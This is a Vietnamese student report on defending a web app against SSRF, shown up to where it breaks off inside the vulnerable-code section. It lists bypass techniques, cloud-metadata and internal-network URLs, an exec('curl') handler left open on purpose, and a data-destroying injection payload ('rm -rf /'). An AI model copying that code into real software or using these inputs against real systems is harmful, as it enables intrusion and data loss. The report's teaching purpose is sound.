@@ -1,0 +1,1280 @@
+
+===== 1 =====
+Bao Cao Mon Phat Trien Phan Mem Web An Toan
+Phát triển phần mềm cho các thiết bị di động (Đại học Điện lực)
+Scan to open on Studeersnel
+Studocu is not sponsored or endorsed by any college or university
+Bao Cao Mon Phat Trien Phan Mem Web An Toan
+Phát triển phần mềm cho các thiết bị di động (Đại học Điện lực)
+Scan to open on Studeersnel
+Studocu is not sponsored or endorsed by any college or university
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+lOMoARcPSD|35192682
+
+===== 2 =====
+BỘ CÔNG THƯƠNG
+TRƯỜNG ĐẠI HỌC ĐIỆN LỰC
+KHOA CÔNG NGHỆ THÔNG TIN
+BÁO CÁO CHUYÊN ĐỀ HỌC PHẦN
+PHÁT TRIỂN PHẦN MỀM WEB AN TOÀN
+XÂY DỰNG ỨNG DỤNG WEB AN TOÀN
+CHỐNG TẤN CÔNG SSRF
+Hà Nội, tháng 12 năm 2025
+Giảng viên hướng dẫn : TS. CẤN ĐỨC ĐIỆP
+Sinh viên thực hiện : VŨ TIẾN TÀI
+: NGUYỄN ĐỨC NAM
+Ngành : CÔNG NGHỆ THÔNG TIN
+Chuyên ngành : CÔNG NGHỆ PHẦN MỀM
+Lớp : D17CNPM3
+Khóa : 2022 - 2027
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 3 =====
+LỜI CẢM ƠN
+Trước tiên, chung em xin gửi lời cảm ơn chân thành và sâu sắc nhất đến
+quýthầycôtrongkhoaCôngnghệThôngtintạiTrườngĐạihọcĐiệnLực.Nhờ
+sự giảng dạy và hướng dẫn tận tình của quý thầy cô, chung em đã tiếp thu được
+những kiến thức quý báu, tạo nền tảng vững chắc cho sự nghiệp tương lai của
+chungem.
+Chung em cũng xin đặc biệt biết ơn thầy Cấn Đức Điệp, người đã hết
+lòng hướng dẫn, cung cấp những phản hồi quan trọng và đóng góp ý kiến quý
+giágiupchungemhoànthànhbáocáochuyênđềmônPháttriểnphầnmềmweb
+antoànnàyđungthờihạn.
+Chung em cũng xin gửi lời tri ân đến gia đình và bạn bè, những người đã
+luônđộngviên,hỗtrợvàcungcấptàiliệucầnthiếtchochungem.Sựủnghộvà
+giupđỡcủamọingườilànguồnđộnglựctolớnđểchungemhoànthànhbàibáo
+cáocuốimônhọcnày.
+Mặcdùđãcốgắnghếtmình,nhưngdochưacónhiềukinhnghiệmthựctế
+nên rất khó tránh các sai sót và hạn chế trong quá trình thực hiện. Chung em rất
+mong nhận được sự phản hồi và góp ý từ các thầy cô để đề tài của chung em
+đượchoànthiệnhơn.
+Chungemxinchânthànhcảmơn!
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 4 =====
+PHIẾU CHẤM ĐIỂM
+Họ và tên giảng viên Chữ ký Ghi chú
+Giảngviênchấm1:
+Giảngviênchấm2:
+STT Mã sinh viên Họ và tên sinh viên Điểm Chữ ký
+1 22810310033 VũTiếnTài
+2 22810310057 NguyễnĐứcNam
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 5 =====
+MỤC LỤC
+MỞ ĐẦU..................................................................................................................
+CHƯƠNG 1: CƠ SỞ LÝ THUYẾT VÀ TỔNG QUAN CÔNG NGHỆ........ 1
+1.1.TổngquanvềlỗhổngSSRF....................................................................1
+1.1.1.Kháiniệmvàcơchếhoạtđộng......................................................1
+1.1.2.PhânloạitấncôngSSRF................................................................1
+1.1.3.Cáckỹthuậtvượtquacơchếbảomật...........................................2
+1.2.Cáccơchếbảomậtbổtrợ........................................................................3
+1.2.1.CAPTCHA.....................................................................................3
+1.2.2.Xácthựcđayếutố..........................................................................3
+1.3.Côngnghệvàcôngcụsửdụng................................................................4
+1.3.1.NgônngữlậptrìnhvàFramework.................................................4
+1.3.2.Cácthưviệnhỗtrợbảomật...........................................................4
+1.3.3.Môitrườngtriểnkhai.....................................................................4
+CHƯƠNG 2: PHÂN TÍCH VÀ THIẾT KẾ HỆ THỐNG...............................5
+2.1.Môtảbàitoánnghiệpvụ..........................................................................5
+2.1.1.Tổngquanquytrình.......................................................................5
+2.1.2.Xácđịnhyêucầuphichứcnăng....................................................5
+2.2.Phântíchbềmặttấncông........................................................................6
+2.2.1.PhântíchluồngdữliệucủachứcnăngUploadURL....................6
+2.2.2.Môhìnhcácmốiđedọa.................................................................6
+2.3.Thiếtkếgiảiphápantoàn........................................................................7
+2.3.1.Thiếtkếquytrìnhxácthực............................................................7
+2.3.2.ThiếtkếthuậttoánchốngSSRF....................................................8
+2.3.3.Kiếntruchệthốngthửnghiệm.......................................................9
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 6 =====
+CHƯƠNG 3: XÂY DỰNG VÀ TRIỂN KHAI GIẢI PHÁP..........................10
+3.1.Môitrườngvàcấutrucdựán.................................................................10
+3.2.TriểnkhaikỹthuậtchốngSSRF............................................................10
+3.2.1.Mãnguồntồntạilỗhổng.............................................................10
+3.2.2.CácgiảiphápphòngchốngSSRFvàquytrìnhtriểnkhai..........14
+3.3.Triểnkhaicáclớpbảomậtđịnhdanh....................................................19
+3.4.Tổngkếtchương.....................................................................................19
+CHƯƠNG 4: THỰC NGHIỆM VÀ ĐÁNH GIÁ KẾT QUẢ........................20
+4.1.Môitrườngvàkịchbảnthửnghiệm......................................................20
+4.1.1.Cấuhìnhmôitrường....................................................................20
+4.1.2.Cáckịchbảnkiểmthử..................................................................21
+4.2.KếtquảthửnghiệmtấncôngSSRF.......................................................21
+4.2.1.Cấpđộ0:Tảiảnhhợplệ..............................................................21
+4.2.2.Cấpđộ1:Đánhcắpmãnguồnvàcấuhình.................................21
+4.2.3.Cấpđộ2:Quétvàtấncôngmạngnộibộ.....................................25
+4.2.4.Cấpđộ3:Tấncônghạtầngcloud...............................................27
+4.2.5.Cấpđộ4:Ẩndanhvàbypass.......................................................31
+4.2.6.Cấpđộ5:Tấncôngtừchốidịchvụ.............................................32
+4.3. Đánh giá tổng quát............................................................................... 33
+TÀI LIỆU THAM KHẢO................................................................................. 37
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 7 =====
+DANH MỤC HÌNH ẢNH
+Hình4.1:GiaodiệnchứcnăngThêmphươngtiệnmớiápdụngphòngchốnglỗi
+bảomậtSSRF.......................................................................................................20
+Hình4.2:Ảnhkếtquảkịchbảntảiảnhhợplệ...................................................21
+Hình4.3:Ảnhthựchiệngửipayload..................................................................22
+Hình4.4:Kếtquảcấutructhưmụccủawebsiteđượcgửitớiserverhacker....22
+Hình4.5:Thôngtinfile.envmàhackernhậnđược...........................................23
+Hình4.6:KếtquảHackernhậnđượckhigọilệnhđọcfilepackage.json..........23
+Hình4.7:KếtquảHackernhậnđượckhigọilệnhđọccấuhìnhmạng.............24
+Hình4.8:KếtquảHackernhậnđượckhigọilệnhkiểmtraMySQL................25
+Hình4.9:KếtquảHackernhậnđượckhigọilệnhkiểmtảPostpreSQL...........25
+Hình4.10:Kếtquảkhichạyhttp://192.168.1.1.................................................26
+Hình4.11:Kếtquảkhichạyhttp://192.168.0.1.................................................27
+Hình4.12:KếtquảHackernhậnđượckhigọilệnhlấyUserDatatừAWS.....29
+Hình4.13:KếtquảHackernhậnđượckhigọilệnhCredential..........................30
+Hình4.14:KếtquảHackernhậnđượckhigọilệnhlấythôngtinProject.........31
+Hình4.15:KếtquảHackernhậnđượckhigọilệnhkiểmtraIPwebsite...........31
+Hình4.16:KếtquảHackernhậnđượckhigọilệnhhackLoopvôtận..............33
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 8 =====
+DANH MỤC BẢNG BIỂU
+Bảng4.1:Bảngđánhgiákếtquảthựcnghiệmcácgiảipháp.............................33
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 9 =====
+MỞ ĐẦU
+Trong kỷ nguyên chuyển đổi số, việc đưa các dịch vụ công như Website
+Đăng ký phương tiện giao thông lên nền tảng trực tuyến là xu hướng tất yếu
+giup giảm tải thủ tục hành chính. Để tối ưu hóa sự tiện lợi, hệ thống cho phép
+người dùng tải hồ sơ và hình ảnh minh chứng thông qua đường dẫn (URL) từ
+cácnguồnlưutrữbênngoàithayvìchỉuploadfiletruyềnthống.
+Tuy nhiên, tính năng này nếu không được kiểm soát chặt chẽ sẽ trở thành
+cửa ngõ cho tấn công SSRF (Server-Side Request Forgery). Kẻ tấn công có thể
+lợidụngmáychủweblàmbànđạpđểgửicácyêucầugiảmạovàomạngnộibộ,
+quétcổnghoặctruycậpdữliệunhạycảm.
+Thực tế cho thấy, trong khi các lỗ hổng như SQL Injection hay XSS
+thường được chu trọng phòng thủ, thì SSRF lại dễ bị bỏ qua hoặc xử lý sơ sài.
+Đặc biệt đối với hệ thống quản lý phương tiện chứa đựng nhiều dữ liệu nhạy
+cảm về tài sản công dân, một sơ hở nhỏ trong việc xử lý yêu cầu ngoại mạng
+cũng có thể tạo điều kiện cho tin tặc leo thang đặc quyền, chiếm quyền kiểm
+soáthệthốngtừbêntrongmàtườnglửabênngoàikhólòngpháthiện.
+Hơn thế nữa, thách thức lớn nhất trong việc phòng chống SSRF nằm ở sự
+đa dạng của các kỹ thuật vượt qua cơ chế bảo mật (bypass). Các biện pháp lọc
+đơn giản thường không đủ hiệu quả trước những kỹ thuật tinh vi như DNS
+Rebinding, chuyển hướng (HTTP Redirect) hay sử dụng các định dạng địa chỉ
+IP thay thế. Điều này đặt ra yêu cầu cấp thiết phải xây dựng một quy trình kiểm
+trađầuvào(Input Validation)nghiêmngặt và xử lý yêucầu HTTPan toànngay
+từtầngứngdụng.
+Nhậnthứcđượctínhcấpthiếtđó,nhómchungemquyếtđịnhthựchiệnđề
+tài: "Xây dựng ứng dụng web an toàn chống tấn công SSRF". Đề tài tập trung
+phân tích và triển khai các giải pháp phòng chống SSRF triệt để cho chức năng
+đăng ký phương tiện. Bên cạnh đó, nhằm hướng tới một kiến truc bảo mật đa
+lớp (Defense in Depth), hệ thống cũng sẽ tích hợp thêm CAPTCHA để chống
+tấncôngtựđộngvàxácthựchaiyếutố(2FA),đảmbảotínhtoànvẹnvàantoàn
+caonhấtchodữliệungườidùng.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 10 =====
+1
+CHƯƠNG 1: CƠ SỞ LÝ THUYẾT VÀ
+TỔNG QUAN CÔNG NGHỆ
+1.1. Tổng quan về lỗ hổng SSRF
+1.1.1. Khái niệm và cơ chế hoạt động
+Server-SideRequestForgery(SSRF)làmộtloạilỗhổngbảomậtwebcho
+phép kẻ tấn công lợi dụng máy chủ ứng dụng (Web Server) để gửi các yêu cầu
+HTTP (HTTP Requests)đến một địachỉtên miền hoặc IPbất kỳ do kẻ tấn công
+chỉđịnh.
+Trong mô hình ứng dụng web thông thường, máy chủ chỉ nhận yêu cầu từ
+ngườidùngvàtrảvềkếtquả.Tuynhiên,vớiSSRF,máychủtrởthànhmột"proxy"
+trunggian.Kẻtấncônglợidụngđiềunàyđểbuộcmáychủkếtnốiđến:
+ Các hệ thống nội bộ (Internal Network) nằm sau tường lửa mà người ngoài
+khôngthểtruycậptrựctiếp.
+ Cácdịchvụloopback(localhost/127.0.0.1)trênchínhmáychủđó.
+ Cáchệthốngbênngoàikhác(Third-partysystems).
+Vídụđiểnhình:Mộtchứcnăng"TảiảnhtừURL"hoạtđộngnhưsau:
+ Ngườidùngnhập:http://example.com/image.jpg
+ MáychủnhậnURL=>Tảiảnhvề=>Hiểnthịchongườidùng.
+Kẻ tấn công khai thác bằng cách nhập: http://127.0.0.1:8080/admin hoặc
+http://169.254.169.254/latest/meta-data/ (đối với môi trường Cloud AWS). Nếu
+không có cơ chế kiểm soát, máy chủ sẽ thực hiện truy vấn này và trả về dữ liệu
+nhạycảmchokẻtấncông.
+1.1.2. Phân loại tấn công SSRF
+Dựa trên phản hồi từ máy chủ, lỗ hổng bảo mật SSRF thường được chia
+thànhhailoạichính:
+ BasicSSRF(In-bandSSRF):Đâylàdạngphổbiếnnhất,nơikếtquảcủayêu
+cầu giả mạo được hiển thị trực tiếp cho kẻ tấn công. Ví dụ: Khi kẻ tấn công
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 11 =====
+2
+nhập URL nội bộ, nội dung của trang web nội bộ hoặc file hệ thống sẽ được
+hiểnthịngaytrêngiaodiệnwebhoặctrongmãnguồntrảvề.
+ Blind SSRF: Trong trường hợp này, máy chủ thực hiện yêu cầu nhưng
+không trả lại nội dung phản hồi (response body) cho người dùng. Kẻ tấn
+công phải suy luận dựa trên các dấu hiệu gián tiếp như: thời gian phản hồi
+(Time-based),mãlỗiHTTP (Error-based),hoặcquansátlogstrênservercủa
+chínhhọđểxácnhậnlỗhổngtồntại.
+1.1.3. Các kỹ thuật vượt qua cơ chế bảo mật
+Việc phòng chống SSRF là một thách thức lớn do sự tinh vi của các kỹ
+thuậttấncông(BypassFilter):
+ Sử dụng các định dạng IP khác (IP Obfuscation): Thay vì dùng IP chuẩn
+(Dotted-decimal)như127.0.0.1,kẻtấncôngsửdụng:
+ Hệthậplụcphân(Hex):0x7f000001
+ Hệbátphân(Octal):0177.0.0.1
+ Hệthậpphân(Decimal/Integer):2130706433
+ Rutgọn:127.1
+ Cácbộlọc(Filter)sửdụngRegexđơngiảnthườngbỏsótcácdạngnày.
+ DNS Rebinding: Đây làkỹ thuật nâng cao nhằm đánh lừa quy trình kiểm tra
+"Time-of-check vs Time-of-use" (TOCTOU). Kẻ tấn công cấu hình một tên
+miềnattack.comvớiTTL(TimeToLive)cựcngắn.
+ Lần1 (Check):Serverphân giải attack.comraIPhợplệ (VD:8.8.8.8)->
+Chophépđiqua.
+ Lần 2 (Fetch): Khi Server thực sự kết nối, tên miền đã trỏ về IP nội bộ
+(VD:127.0.0.1)->Tấncôngthànhcông.
+ HTTP Redirect (Chuyển hướng): Kẻ tấn công cung cấp một URL hợp lệ,
+nhưngURLđólạitrảvềmãtrạngthái3xx(Redirect)trỏđếnmộtđịachỉnội
+bộ.NếuthưviệnHTTPtrênservertựđộngtuântheoredirect,bộlọcbanđầu
+sẽbịvôhiệuhóa.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 12 =====
+3
+1.2. Các cơ chế bảo mật bổ trợ
+Để xây dựng một hệ thống đăng ký phương tiện an toàn toàn diện, bên
+cạnh việc chống SSRF, đề tài áp dụng nguyên lý "Bảo mật theo chiều sâu"
+(DefenseinDepth)vớicáclớpbảovệđịnhdanh.
+1.2.1. CAPTCHA
+CAPTCHA (Completely Automated Public Turing test to tell Computers
+and Humans Apart) là biện pháp kiểm thử tự động nhằm phân biệt máy tính và
+con người. Trong bối cảnh website đăng ký phương tiện, CAPTCHA đóng vai
+tròquantrọngtrongviệc:
+ ChốnglạicáccuộctấncôngBrute-forcevàotrangđăngnhập.
+ Ngăn chặn việc spam đăng ký tài khoản hoặc spam tải file tự động làm quá
+tảitàinguyênhệthống(DoS).
+ Công nghệ sử dụng phổ biến hiện nay là reCAPTCHA v2/v3 của Google
+hoặccácthưviệntạoảnhnhiễutruyềnthống.
+1.2.2. Xác thực đa yếu tố
+Xác thực hai yếu tố (Multi-Factor Authentication - 2FA) yêu cầu người
+dùngcungcấphaibằngchứngxácthựckhácnhauđểtruycậptàikhoản:
+ Somethingyouknow:Mậtkhẩuđăngnhập.
+ Something you have: Mã OTP (One-Time Password) được tạo ra trên thiết
+bịcánhân(điệnthoại).
+Trong đề tài này, nhóm sử dụng cơ chế TOTP (Time-based One-Time
+Password) theo chuẩn RFC 6238. Mã TOTP được sinh ra dựa trên một khóa bí
+mật (Secret Key) được chia sẻ giữa máy chủ và ứng dụng (như Google
+Authenticator) kết hợp với mốc thời gian hiện tại. Điều này đảm bảo rằng ngay
+cả khi kẻ tấn công đánh cắp được mật khẩu,họ vẫn không thể truy cập hệ thống
+nếukhôngcóthiếtbịtạomãcủangườidùng.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 13 =====
+4
+1.3. Công nghệ và công cụ sử dụng
+1.3.1. Ngôn ngữ lập trình và Framework
+ Node.js (Backend): Sử dụng môi trường Node.js để xây dựng phía máy chủ
+do khả năng xử lý I/O không đồng bộ mạnh mẽ, phù hợp với các ứng dụng
+webthờigianthực.
+ Express.js: Framework giup định tuyến và xử lý các HTTP request, hỗ trợ
+xâydựngAPInhanhchóng.
+ ReactJS (Frontend): Xây dựng giao diện người dùng tương tác, cho phép
+ngườidùngnhậpthôngtinvàURLảnhmượtmà.
+1.3.2. Các thư viện hỗ trợ bảo mật
+ Axios / Node-fetch: Thư viện HTTP Client dùng để thực hiện chức năng tải
+ảnhtừURL(đốitượngchínhđểcấuhìnhchốngSSRF).
+ Speakeasy / OTPAuth: Thư viện hỗ trợ tạo và kiểm tra mã TOTP cho tính
+năng2FA.
+ QRCode: Thư viện tạo mã QR để người dùng quét vào ứng dụng Google
+Authenticator.
+1.3.3. Môi trường triển khai
+Docker (Tùy chọn): Sử dụng để giả lập môi trường mạng, tạo các
+container đóng vai trò là "mạng nội bộ" nhằm thử nghiệm kịch bản tấn công
+SSRFmộtcáchantoànvàtrựcquan.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 14 =====
+5
+CHƯƠNG 2: PHÂN TÍCH VÀ THIẾT KẾ HỆ THỐNG
+2.1. Mô tả bài toán nghiệp vụ
+2.1.1. Tổng quan quy trình
+Hệ thống Website Đăng ký phương tiện giao thông được xây dựng nhằm
+phục vụ nhu cầu đăng ký xe trực tuyến của người dân. Quy trình nghiệp vụ
+chínhbaogồmcácbướcsau:
+ Đăngnhập &Xácthực:Ngườidùngtruycậphệthống,thựchiện đăngnhập.
+Tại đây, hệ thống yêu cầu vượt qua bài kiểm tra CAPTCHA để xác nhận
+người dùng thật. Sau khi nhập đung mật khẩu, người dùng phải nhập mã
+OTP(2FA)từứngdụngGoogleAuthenticatorđểhoàntấtphiênđăngnhập.
+ Nhậpthôngtinphươngtiện:Ngườidùngđiềncácthôngtinđịnhdanhcủaxe
+(Sốkhung,sốmáy,loạixe,chủsởhữu...).
+ Tảiảnhminhchứng(Chứcnăngtrọngtâm): Thayvìuploadfiletừmáytính,
+người dùng cung cấp đường dẫn (URL) ảnh xe hoặc ảnh giấy tờ từ các dịch
+vụ lưu trữ đám mây (Google Drive, Dropbox, hoặc các host ảnh công khai).
+HệthốngsẽtựđộngtảiảnhtừURLđóvềmáychủlưutrữ.
+ Lưuhồsơ:Saukhitảiảnhthànhcông,hệthốnglưutoànbộthôngtinvàocơ
+sởdữliệuvàtrảvềkếtquảđăngký.
+2.1.2. Xác định yêu cầu phi chức năng
+ Tínhtoànvẹn:Dữliệuảnhtảivềphảiđunglàfileảnh,khôngchứamãđộc.
+ Tính bảo mật: Chức năng tải ảnh từ URL không được phép truy cập vào
+mạngnộibộcủamáychủ.
+ Tính sẵn sàng: Hệ thống không bị treo hoặc từ chối dịch vụ (DoS) khi xử lý
+cácfileảnhquálớnhoặccáckếtnốitimeout.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 15 =====
+6
+2.2. Phân tích bề mặt tấn công
+Đây là phần phân tích các rủi ro an ninh mạng tiềm ẩn trong quy trình
+nghiệpvụnêutrên,tậptrungvàochứcnăng"NhậpURL".
+2.2.1. Phân tích luồng dữ liệu của chức năng Upload URL
+Khi người dùng nhập URL (ví dụ: http://example.com/xe-may.jpg), luồng
+dữliệudiễnranhưsau:
+ Client(User):GửichuỗiURLlênServer.
+ Server (Application): Nhận chuỗi URL -> Sử dụng thư viện HTTP Client
+(nhưAxios/Curl)->GửirequestđếnURLđó.
+ Target:Máychủchứaảnhtrảvềdữliệu(Fileảnh).
+ Server(Application):LưufileảnhvàhiểnthịlạichoClient.
+Vấn đề: Máy chủ ứng dụng (Web Server) thường được đặt trong vùng
+DMZ hoặc có quyền truy cập vào các vùng mạng nội bộ (Internal
+Network/DatabaseServer)đểvậnhành.NếuServertintưởngtuyệtđốivàoURL
+người dùng gửi lên, nó sẽ trở thành "bàn đạp" để tấn công các thành phần phía
+saunó.
+2.2.2. Mô hình các mối đe dọa
+Nhómxácđịnhcác kịchbản tấn công SSRFnguy hiểmnhất cóthểxảy ra
+vớihệthốngđăngkýphươngtiện:
+ Kịchbản1:Quétcổngmạngnộibộ(InternalPortScanning)
+ Mô tả: Kẻ tấn công nhập các URL trỏ về mạng nội bộ, ví dụ:
+http://192.168.1.10:3306 (Cổng MySQL) hoặc http://127.0.0.1:22 (Cổng
+SSH).
+ Dấu hiệu: Dựa vào thời gian phản hồi (Response Time) hoặc thông báo
+lỗi khác nhau, kẻ tấn công xác định được cổng nào đang mở (Open) và
+dịchvụnàođangchạy,từđólênkếhoạchtấncôngsâuhơn.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 16 =====
+7
+ Kịchbản2:TruycậpdịchvụMetadata(CloudMetadataAttacks)
+ Mô tả: Nếu hệ thống được triển khai trên nền tảng đám mây (AWS,
+GoogleCloud,Azure),kẻtấncôngcóthểnhậpURLđặcbiệt:
+http://169.254.169.254/latest/meta-data/.
+ Hậu quả: Trả về các thông tin nhạy cảm như Security Credentials,
+Access Keys, Token. Kẻ tấn công có thể dùng các key này để chiếm
+quyềnđiềukhiểntoànbộhạtầngcloudcủatổchức.
+ Kịchbản3:Tấncôngtừchốidịchvụ(DoS)
+ Mô tả: Kẻ tấn công nhập URL trỏ đến một file có dung lượng cực lớn
+hoặcmộtluồngdữliệuvôtận(như/dev/urandom).
+ Hậu quả: Máy chủ dành hết RAM/CPU để tải file này, dẫn đến tê liệt hệ
+thống,ngườidùngkháckhôngthểđăngkýphươngtiện.
+2.3. Thiết kế giải pháp an toàn
+Dựa trên phân tích rủi ro, nhóm đề xuất kiến truc bảo mật với các lớp
+kiểmsoátnhưsau:
+2.3.1. Thiết kế quy trình xác thực
+TrướckhitiếpcậnchứcnăngUpload,ngườidùngđượcbảovệbởi2lớp:
+ Lớp1-CAPTCHA: Tíchhợp GooglereCAPTCHA v2vàoformđăngnhập.
+Server sẽ verify token từ Client với Google Server trước khi xử lý
+username/password.
+ Lớp 2 - 2FA (TOTP):Khi đăng nhập thành công, Server yêu cầu mã 6 số.
+Server sử dụng thư viện mã hóa để kiểm tra mã này khớp với SecretKey đã
+lưutrongDB(theothuậttoánHMAC-SHA1).
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 17 =====
+8
+2.3.2. Thiết kế thuật toán chống SSRF
+Đây là logic xử lý an toàn (Secure Coding Logic) sẽ được triển khai ở
+phía Backend. Quy trình kiểm tra URL sẽ tuân thủ nguyên tắc "Defense in
+Depth"(Phòngthủnhiềulớp):
+Sơđồthuậttoánxửlý:
+ InputValidation(Kiểmtrađịnhdạng):
+ URLphảibắtđầubằnghttp://hoặchttps://.
+ Loại bỏ các ký tự lạ hoặc các scheme nguy hiểm (như file://, gopher://,
+ftp://).
+ DNSResolution(Phângiảitênmiền):
+ Hệthốngkhônggửirequestngaylậptức.
+ Thựchiệnphângiảitênmiền(Hostname)trongURLthànhđịachỉIP.
+ Vídụ:example.com->93.184.216.34.
+ IP Filtering (Bộ lọc IP): Kiểm tra địa chỉ IP vừa phân giải được. Nếu IP
+thuộcdanhsáchđen(Blacklist)sauđâythìCHẶNNGAY:
+ Loopback:127.0.0.0/8(::1)
+ PrivateNetwork(ClassA):10.0.0.0/8
+ PrivateNetwork(ClassB):172.16.0.0/12
+ PrivateNetwork(ClassC):192.168.0.0/16
+ Link-local/CloudMetadata:169.254.0.0/16
+ Mụcđích:Ngănchặntruycậpvàobấtkỳtàinguyênnộibộnào.
+ RequestExecution(Thựchiệnyêucầuantoàn):
+ SaukhiIPhợplệ,thựchiệngửirequesttảiảnh.
+ Cấu hình quan trọng: Tắt tính năng tự động chuyển hướng (Follow
+Redirects=False).
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 18 =====
+9
+ Lýdo: Kẻ tấn công có thể dùng một domain hợp lệ nhưng domain đó lại
+trả về mã 302 Redirect trỏ đến 127.0.0.1. Việc tắt redirect ngăn chặn kỹ
+thuậtbypassnày.
+ ResponseValidation(Kiểmtradữliệutrảvề):
+ KiểmtraContent-Typephảilàimage(image/jpeg,image/png).
+ Kiểmtrakíchthướcfile(tránhDoS).
+2.3.3. Kiến trúc hệ thống thử nghiệm
+Đểminhchứngchogiảipháp,nhómsẽxâydựngmôhìnhgiảlậpgồm:
+ Attacker:Máytínhngườidùnggửipayloadđộchại.
+ Vulnerable Web Server (Node.js): Ứng dụng đăng ký phương tiện (Nơi áp
+dụngcácbiệnphápbảovệ).
+ Internal Service (Mục tiêu): Một server giả lập chạy ở cổng 8080 hoặc 3000
+trên localhost, chứa filesecret.txt mô phỏng dữ liệu mật.Mụctiêu của đề tài
+làchứngminhhệthốngcóthểchặnkếtnốiđếnServicenày.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 19 =====
+10
+CHƯƠNG 3: XÂY DỰNG VÀ TRIỂN KHAI GIẢI PHÁP
+3.1. Môi trường và cấu trúc dự án
+Để hiện thực hóa các giải pháp bảo mật đã thiết kế, nhóm chung em xây
+dựng ứng dụng web dựa trên nền tảng Node.js kết hợp với framework Express.
+CấutrucdựánđượctổchứctheomôhìnhMVC(Model-View-Controller) để
+táchbiệtrõrànggiữalogicxửlývàgiaodiện.
+Cácthưviện(packages)chínhđượcsửdụng:
+ express:Khởitạoservervàđịnhtuyến(routing).
+ axios: Thư viện HTTP Client dùng để gửi request tải ảnh (đối tượng chính
+cầnbảovệ).
+ dns:ThưviệnlõicủaNode.jsdùngđểphângiảitênmiền.
+ speakeasy:HỗtrợtạovàxácthựcmãTOTP(2FA).
+ ip:ThưviệnhỗtrợkiểmtrađịachỉIP(Public/Private).
+3.2. Triển khai kỹ thuật chống SSRF
+Đây là phần cốt lõi của đề tài. Nhóm chung em sẽ trình bày sự khác biệt
+giữađoạnmãtồntạilỗhổngvàđoạnmãđãđượcválỗiantoàn.
+3.2.1. Mã nguồn tồn tại lỗ hổng
+ Kịch bản 1: Sử dụng công cụ hệ thống đa năng (curl) thay vì thư viện
+chuyêndụng:
+ Mãcode:
+const express = require('express');
+const router = express.Router();
+const { exec } = require('child_process');
+router.post('/demo-ssrf', (req, res) => {
+const { imageUrl } = req.body;
+// DÒNG CODE "CHÍ TỬ":
+const command = `curl "${imageUrl}"`;
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 20 =====
+11
+console.log(`[Executing]: ${command}`);
+exec(command, { encoding: 'buffer' }, (error, stdout, stderr) => {
+if (error) {
+return res.status(500).json({
+error: "Lỗi thực thi lệnh",
+details: stderr.toString()
+});
+}
+const base64 = stdout.toString('base64');
+res.json({
+message: "Thực thi curl thành công",
+content: `data:image/jpeg;base64,${base64}`,
+raw_base64: base64 // Dùng cái này nếu muốn decode xem text
+});
+});
+});
+module.exports = router;
+ Nguyênnhân:lỗiđếntừviệcsửdụngcôngcụhệthốngquámạnhmẽmà
+khôngcóràochắn.
+ Hàmnàygọitrựctiếpshellhệđiềuhành(/bin/sh).Nókhôngchỉthực
+hiện request mạng mà còn cho phép thực thi lệnh hệ thống nếu input
+khôngđượclàmsạch(Sanitization).
+ curl hỗ trợ đa giao thức: curl không chỉ biết HTTP. Nó hỗ trợ file://,
+gopher://, dict://, v.v. Lập trình viên không giới hạn protocol, nên
+hackercóthểdùngbấtcứgiaothứcnào
+ Hậuquả:
+ Local File Inclusion (LFI): Hacker nhập file:///etc/passwd để lấy nội
+dungfilehệthống.
+ Remote Code Execution (RCE): Do dùng template literal `curl
+"${imageUrl}"`, hacker có thể nhập http://google.com"; rm -rf /;
+echo ". Dấu " sẽ đóng chuỗi url và ; sẽ chạy lệnh tiếp theo (xóa dữ
+liệuserver).
+ Kịchbản2:"Bộlọcngâythơ"(WeakBlacklist)
+Lập trình viên nhận ra nguy hiểm và cố gắng "vá" lỗi bằng cách cấm các
+từkhóanhạycảmnhưlocalhosthay127.0.0.1.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 21 =====
+12
+ Mãcode:
+const express = require('express');
+const router = express.Router();
+const { exec } = require('child_process');
+router.post('/demo-ssrf', (req, res) => {
+const { imageUrl } = req.body;
+// DÒNG CODE "CHÍ TỬ":
+// SAI LẦM: Blacklist không đầy đủ
+const blockList = ['localhost', '127.0.0.1', '0.0.0.0'];
+// Nếu URL chứa từ khóa cấm thì chặn ngay
+if (blockList.some(keyword => imageUrl.includes(keyword))) {
